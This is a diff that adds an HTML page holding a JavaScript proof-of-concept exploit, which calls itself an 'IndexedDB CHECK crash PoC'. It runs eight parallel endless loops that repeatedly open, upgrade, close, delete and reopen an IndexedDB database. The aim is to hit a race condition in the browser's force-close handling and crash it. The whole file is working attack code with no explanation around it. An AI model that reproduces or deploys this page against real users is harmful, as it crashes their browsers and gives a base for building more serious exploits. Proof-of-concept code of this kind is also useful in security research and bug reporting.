@@ -1,0 +1,70 @@
+<!DOCTYPE html>
+<html>
+<body>
+<script>
+const DB = "race_db";
+
+// Number of parallel workers (increase if needed)
+const WORKERS = 8;
+
+// Each worker aggressively triggers force-close race
+function startWorker(id) {
+
+    async function loop() {
+
+        while (true) {
+
+            try {
+
+                // Step 1: Open database with version upgrade
+                let req = indexedDB.open(DB, Math.floor(Math.random() * 100000) + 2);
+
+                req.onupgradeneeded = function(e) {
+                    let db = e.target.result;
+
+                    // Create store to force real DB initialization
+                    try {
+                        db.createObjectStore("store_" + Math.random());
+                    } catch(e) {}
+
+                    // Immediately close to enter force-close state
+                    db.close();
+                };
+
+                req.onsuccess = function(e) {
+
+                    let db = e.target.result;
+
+                    // Step 2: Close immediately
+                    db.close();
+
+                    // Step 3: Delete database (this triggers force_closing_)
+                    indexedDB.deleteDatabase(DB);
+
+                    // Step 4: Immediately reopen (hits CHECK window)
+                    for (let i = 0; i < 20; i++) {
+                        indexedDB.open(DB, Math.floor(Math.random() * 100000) + 2);
+                    }
+                };
+
+                req.onerror = function() {};
+
+            } catch(e) {}
+
+            // Tiny delay improves race precision
+            await new Promise(r => setTimeout(r, 0));
+        }
+    }
+
+    loop();
+}
+
+// Start multiple parallel workers
+for (let i = 0; i < WORKERS; i++) {
+    startWorker(i);
+}
+
+console.log("IndexedDB CHECK crash PoC running...");
+</script>
+</body>
+</html>
